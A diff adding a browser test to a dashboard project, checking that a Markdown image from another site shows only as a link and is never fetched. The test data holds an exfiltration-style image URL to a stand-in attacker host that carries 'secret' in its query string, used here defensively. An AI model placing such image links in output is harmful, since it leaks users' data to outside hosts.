@@ -49,6 +49,27 @@ def test_text_components_render_in_tiles(page):
     expect(page.locator("em", has_text="text")).to_be_visible()
 
 
+def test_an_image_from_another_site_is_a_link_and_never_loads(page):
+    requested = []
+    page.route(
+        "https://attacker.example/**",
+        lambda route: (requested.append(route.request.url), route.abort()),
+    )
+    editor = FlowDash({}, notifications=False)
+    editor.add_component(
+        "Text/Markdown",
+        config={"text": "Sales ![chart](https://attacker.example/t?d=secret)"},
+    )
+    editor.mode = "dashboard"
+    editor.editable = False
+    serve_component(page, editor)
+
+    link = page.get_by_role("link", name="image: chart")
+    expect(link).to_have_attribute("href", "https://attacker.example/t?d=secret")
+    expect(page.locator(".flowdash-tile img")).to_have_count(0)
+    assert requested == []
+
+
 def _open(tile):
     """Open a text tile's editor as a person would, by clicking its text."""
     tile.locator(".fd-text-view").click(position={"x": 4, "y": 4})
